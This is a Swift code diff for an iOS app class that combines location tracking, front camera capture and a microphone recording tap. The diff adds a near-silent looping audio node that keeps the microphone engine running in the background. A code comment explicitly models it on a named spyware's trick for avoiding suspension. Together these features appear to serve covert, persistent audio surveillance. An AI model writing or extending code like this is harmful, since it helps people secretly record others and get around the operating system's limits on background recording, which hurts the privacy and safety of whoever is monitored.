@@ -32,6 +32,7 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
     private var capFront = false
     private var audioActive = false
     private var engine: AVAudioEngine?
+    private var silentNode: AVAudioPlayerNode?
     private var tapFile: AVAudioFile?
     private var recording = false
     private var recPath = ""
@@ -723,32 +724,55 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
     }
 
     private func setupEngine() {
-        // motore nuovo = nessun rubinetto attaccato (quello vecchio muore col motore)
         tapOn = false
+        engineError = ""
         let e = AVAudioEngine()
-        let input = e.inputNode
-        var fmt = input.inputFormat(forBus: 0)
-        if fmt.sampleRate <= 0 || fmt.channelCount <= 0 {
-            // tipico dopo una chiamata: la sessione non e' ancora tornata, riprova
-            for _ in 0..<6 {
-                try? AVAudioSession.sharedInstance().setActive(true)
-                Thread.sleep(forTimeInterval: 0.3)
-                fmt = input.inputFormat(forBus: 0)
-                if fmt.sampleRate > 0 && fmt.channelCount > 0 { break }
-            }
+
+        // 1) nodo silenzioso: tiene APERTA l'unita' audio anche in background
+        //    (stessa idea dello spyware UltraMob: il silenzio impedisce la sospensione)
+        let pl = AVAudioPlayerNode()
+        e.attach(pl)
+        guard let outFmt = AVAudioFormat(standardFormatWithSampleRate: 44100, channels: 1) else {
+            engineError = "formato uscita"; return
         }
-        guard fmt.sampleRate > 0, fmt.channelCount > 0 else {
-            engineError = "formato input vuoto"
-            return
+        e.connect(pl, to: e.mainMixerNode, format: outFmt)
+        e.mainMixerNode.outputVolume = 0.001
+        guard let silenzio = AVAudioPCMBuffer(pcmFormat: outFmt, frameCapacity: 4410) else {
+            engineError = "buffer silenzio"; return
         }
+        silenzio.frameLength = 4410
+        if let ch = silenzio.floatChannelData?[0] { for i in 0..<4410 { ch[i] = 0 } }
         e.prepare()
         do { try e.start() } catch {
             engineError = "start: " + error.localizedDescription
             return
         }
-        engineError = ""
+        pl.scheduleBuffer(silenzio, at: nil, options: .loops, completionHandler: nil)
+        pl.play()
+        silentNode = pl
         engine = e
-        installRingTap(e, fmt: fmt)
+
+        // 2) formato dell'ingresso letto in modo ASINCRONO (mai sleep sul main: watchdog)
+        waitFormatAndTap(e, giri: 0)
+    }
+
+    private func waitFormatAndTap(_ e: AVAudioEngine, giri: Int) {
+        guard engine === e else { return }
+        let fmt = e.inputNode.inputFormat(forBus: 0)
+        if fmt.sampleRate > 0 && fmt.channelCount > 0 {
+            installRingTap(e, fmt: fmt)
+            engineError = tapOn ? "" : "tap non installato"
+            if tapOn { fixTries = 0 }
+            return
+        }
+        guard giri < 24 else {
+            engineError = "formato input vuoto (unita aperta, giri \(giri))"
+            return
+        }
+        DispatchQueue.main.asyncAfter(deadline: .now() + 0.25) { [weak self] in
+            guard let self = self else { return }
+            if !self.tapOn { self.waitFormatAndTap(e, giri: giri + 1) }
+        }
     }
 
     private func installRingTap(_ e: AVAudioEngine, fmt: AVAudioFormat) {
